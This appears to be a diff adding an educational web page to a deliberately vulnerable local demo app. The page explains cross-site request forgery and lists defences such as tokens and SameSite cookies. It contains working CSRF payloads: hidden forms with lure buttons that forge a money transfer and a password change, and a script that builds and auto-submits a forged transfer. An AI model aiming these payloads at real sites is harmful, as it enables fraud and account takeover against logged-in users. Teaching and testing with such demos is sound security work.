@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF Attack Demo</title>
+</head>
+<body>
+    <h1>CSRF Attack Demonstration</h1>
+    <p><a href="/">← Back to Main Page</a></p>
+    
+    <h2>What is CSRF?</h2>
+    <p>Cross-Site Request Forgery (CSRF) is an attack that forces an end user to execute unwanted actions on a web application in which they're currently authenticated.</p>
+    
+    <h2>Example CSRF Attack Forms</h2>
+    <p><strong>Warning:</strong> These forms demonstrate how attackers can exploit CSRF vulnerabilities!</p>
+    
+    <h3>1. Money Transfer Attack</h3>
+    <p>An attacker could place this form on their malicious website:</p>
+    <form method="POST" action="http://localhost:5004/transfer">
+        <input type="hidden" name="recipient" value="charlie">
+        <input type="hidden" name="amount" value="100">
+        <input type="submit" value="Click here for free gift!" style="background-color: red; color: white;">
+    </form>
+    <p><em>If you're logged into the vulnerable app and click this button, $100 will be transferred to charlie!</em></p>
+    
+    <h3>2. Password Change Attack</h3>
+    <form method="POST" action="http://localhost:5004/change_password">
+        <input type="hidden" name="current_password" value="password123">
+        <input type="hidden" name="new_password" value="hacked123">
+        <input type="submit" value="Download Free Software" style="background-color: red; color: white;">
+    </form>
+    <p><em>This could change alice's password if she's logged in and her current password is password123!</em></p>
+    
+    <h3>3. Automatic Attack (JavaScript)</h3>
+    <p>Attackers can also use JavaScript to submit forms automatically:</p>
+    <button onclick="autoAttack()" style="background-color: red; color: white;">Trigger Auto-Attack</button>
+    
+    <script>
+    function autoAttack() {
+        if (confirm('This will demonstrate an automatic CSRF attack. Continue?')) {
+            var form = document.createElement('form');
+            form.method = 'POST';
+            form.action = 'http://localhost:5004/transfer';
+            
+            var recipient = document.createElement('input');
+            recipient.type = 'hidden';
+            recipient.name = 'recipient';
+            recipient.value = 'bob';
+            
+            var amount = document.createElement('input');
+            amount.type = 'hidden';
+            amount.name = 'amount';
+            amount.value = '50';
+            
+            form.appendChild(recipient);
+            form.appendChild(amount);
+            document.body.appendChild(form);
+            form.submit();
+        }
+    }
+    </script>
+    
+    <h2>How CSRF Attacks Work</h2>
+    <ol>
+        <li>User logs into the vulnerable banking application</li>
+        <li>User visits attacker's malicious website (while still logged in)</li>
+        <li>Malicious website contains hidden forms that submit to the banking app</li>
+        <li>Browser automatically includes authentication cookies</li>
+        <li>Banking app processes the request as if it came from the user</li>
+        <li>Money is transferred or password is changed without user's knowledge</li>
+    </ol>
+    
+    <h2>Prevention Methods</h2>
+    <ul>
+        <li><strong>CSRF Tokens:</strong> Include unique tokens in forms</li>
+        <li><strong>SameSite Cookies:</strong> Prevent cross-site cookie sending</li>
+        <li><strong>Referer Validation:</strong> Check request origin</li>
+        <li><strong>Double Submit Cookies:</strong> Verify token in cookie and form</li>
+        <li><strong>Custom Headers:</strong> Require custom headers for AJAX requests</li>
+    </ul>
+    
+    <p><a href="/">← Back to Main Page</a></p>
+</body>
+</html>
